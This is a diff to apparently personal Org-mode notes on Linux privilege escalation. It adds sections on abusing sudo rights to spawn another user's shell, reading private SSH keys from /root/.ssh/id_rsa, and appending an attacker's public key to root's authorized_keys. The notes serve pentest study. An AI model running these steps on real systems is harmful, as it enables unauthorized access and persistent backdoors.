@@ -5,12 +5,74 @@
 #+OPTIONS: toc:2
 
 * Table of Content :TOC:
+- [[#sudo][SUDO]]
+- [[#ssh][SSH]]
 - [[#checklist][Checklist]]
   - [[#hacktricks][HackTricks]]
   - [[#internalallthethings][InternalAllTheThings]]
 - [[#resources][Resources]]
 
+* SUDO
+
+#+begin_src bash
+sudo -l
+#+end_src
+
+It shows the all the commands the commands that can be run using =sudo= for the current user.
+
+eg:
+
+#+begin_src bash
+User vaishakh may run the following commands on vaishakhgk-arch:
+    (user2 : user2) /bin/bash
+#+end_src
+
+This means user =vaishakh= can run =/bin/bash= command as user2, which gives vaishakh full access of user2 since can run shell as that user.
+
+#+begin_src bash
+sudo -u user2 /bin/bash
+#+end_src
+
+This will run =bash= as user2 if have privliage for current user
+
+* SSH
+
+*** Read Permission
+
+If we have read access to =.ssh= directory for specific user, we may read private ssh keys in =/home/user/.ssh/id_rsa= or =/root/.ssh/id_rsa= and use that to login to server.
+
+copy the content id_rsa and save it in host machine
+
+#+begin_src bash
+ssh -i id_rsa root@<ipaddress>
+#+end_src
+
+To ssh with id we got
+
+
+*** Write Permission
+
+If we have write permission to =.ssh= directory we can generate ssh keys locally and save our public key in =.ssh= directory so that we can login
+
+#+begin_src bash
+ssh-keygen -f key
+#+end_src
+
+This will create key, key.pub
+
+Copy content of key.pub to target and add to end of =.ssh/authorized_keys=
+
+eg:
+
+#+begin_src bash
+echo "ssh-rsa AAAAB...SNIP...M= user@parrot" >> /root/.ssh/authorized_keys
+#+end_src
+
+then ssh to target using key
+
 * Checklist
+
+Checklist for Priviliage Escalation information gathering.
 
 ** HackTricks
 
@@ -260,5 +322,6 @@
 - [ ] Check whether Docker is installed on the host
 - [ ] Check whether the current environment is an LXC container
 * Resources
++ [[https://gtfobins.org/][GTFOBins]]
 + [[https://book.hacktricks.wiki/en/linux-hardening/linux-basics/linux-privilege-escalation/index.html][HackTricks]]
 + [[https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Linux%20-%20Privilege%20Escalation.md][PayloadsAllTheThings]]
